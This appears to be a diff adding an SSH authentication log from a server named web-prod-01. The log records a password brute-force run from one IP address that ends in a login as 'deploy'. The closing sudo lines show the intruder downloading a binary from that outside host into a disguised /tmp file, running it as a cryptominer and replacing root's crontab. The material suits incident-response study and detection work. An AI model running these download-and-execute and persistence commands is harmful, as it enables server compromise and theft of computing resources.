@@ -1,0 +1,25 @@
+Dec  5 03:12:01 web-prod-01 sshd[21011]: Invalid user admin from 185.220.101.47 port 51022
+Dec  5 03:12:01 web-prod-01 sshd[21011]: Failed password for invalid user admin from 185.220.101.47 port 51022 ssh2
+Dec  5 03:12:03 web-prod-01 sshd[21013]: Invalid user test from 185.220.101.47 port 51030
+Dec  5 03:12:03 web-prod-01 sshd[21013]: Failed password for invalid user test from 185.220.101.47 port 51030 ssh2
+Dec  5 03:12:05 web-prod-01 sshd[21015]: Invalid user oracle from 185.220.101.47 port 51044
+Dec  5 03:12:05 web-prod-01 sshd[21015]: Failed password for invalid user oracle from 185.220.101.47 port 51044 ssh2
+Dec  5 03:12:07 web-prod-01 sshd[21017]: Failed password for root from 185.220.101.47 port 51052 ssh2
+Dec  5 03:12:09 web-prod-01 sshd[21019]: Failed password for root from 185.220.101.47 port 51060 ssh2
+Dec  5 03:12:11 web-prod-01 sshd[21021]: Failed password for root from 185.220.101.47 port 51068 ssh2
+Dec  5 03:12:13 web-prod-01 sshd[21023]: Failed password for root from 185.220.101.47 port 51076 ssh2
+Dec  5 03:12:15 web-prod-01 sshd[21025]: Invalid user ubuntu from 185.220.101.47 port 51084
+Dec  5 03:12:15 web-prod-01 sshd[21025]: Failed password for invalid user ubuntu from 185.220.101.47 port 51084 ssh2
+Dec  5 03:12:17 web-prod-01 sshd[21027]: Failed password for deploy from 185.220.101.47 port 51092 ssh2
+Dec  5 03:12:19 web-prod-01 sshd[21029]: Failed password for deploy from 185.220.101.47 port 51100 ssh2
+Dec  5 03:12:21 web-prod-01 sshd[21031]: Failed password for deploy from 185.220.101.47 port 51108 ssh2
+Dec  5 03:12:23 web-prod-01 sshd[21033]: Failed password for deploy from 185.220.101.47 port 51116 ssh2
+Dec  5 03:12:25 web-prod-01 sshd[21035]: error: maximum authentication attempts exceeded for deploy from 185.220.101.47 port 51116 ssh2 [preauth]
+Dec  5 03:12:27 web-prod-01 sshd[21037]: Failed password for deploy from 185.220.101.47 port 51124 ssh2
+Dec  5 03:12:29 web-prod-01 sshd[21039]: Accepted password for deploy from 185.220.101.47 port 51132 ssh2
+Dec  5 03:12:29 web-prod-01 sshd[21039]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Dec  5 03:12:31 web-prod-01 systemd-logind[612]: New session 4412 of user deploy.
+Dec  5 03:12:40 web-prod-01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/wget http://185.220.101.47/x86_64.bin -O /tmp/.kworker
+Dec  5 03:12:42 web-prod-01 sudo:   deploy : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/chmod +x /tmp/.kworker
+Dec  5 03:12:43 web-prod-01 sudo:   deploy : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/tmp/.kworker -o pool.minexmr.example:4444
+Dec  5 03:12:50 web-prod-01 crontab[21102]: (root) REPLACE (root)
